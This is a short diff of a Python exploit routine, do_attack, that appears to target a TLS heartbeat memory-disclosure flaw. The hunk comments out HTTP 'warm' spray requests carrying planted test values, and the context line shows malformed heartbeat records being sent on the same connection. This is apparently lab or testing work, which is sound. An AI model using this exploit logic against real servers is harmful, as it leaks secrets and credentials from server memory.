@@ -339,12 +339,12 @@ def do_attack(cfg: AttackConfig) -> int:
                     continue
 
                 # --- Repeated warm cycles: regen + mixed sprays ---
-                for c in range(cfg.warm_cycles):
-                    qs = spray_sets[c % len(spray_sets)]
-                    warm_http(cfg.host, port=cfg.warm_port, path=f"/warm?regen=1&spray={qs}&noise=64", timeout=0.5)
-                    time.sleep(0.02)
-                    warm_http(cfg.host, port=cfg.warm_port, path=f"/warm?spray={qs}&noise=64", timeout=0.5)
-                    time.sleep(0.02)
+                # for c in range(cfg.warm_cycles):
+                #     qs = spray_sets[c % len(spray_sets)]
+                #     warm_http(cfg.host, port=cfg.warm_port, path=f"/warm?regen=1&spray={qs}&noise=64&secret=letmein&name=Alice", timeout=0.5)
+                #     time.sleep(0.02)
+                #     warm_http(cfg.host, port=cfg.warm_port, path=f"/warm?spray={qs}&noise=64&secret=letmein&name=Alice", timeout=0.5)
+                #     time.sleep(0.02)
 
                 # --- Send several malformed heartbeats on this same TLS conn ---
                 hb = build_hb_record(ver, 60)
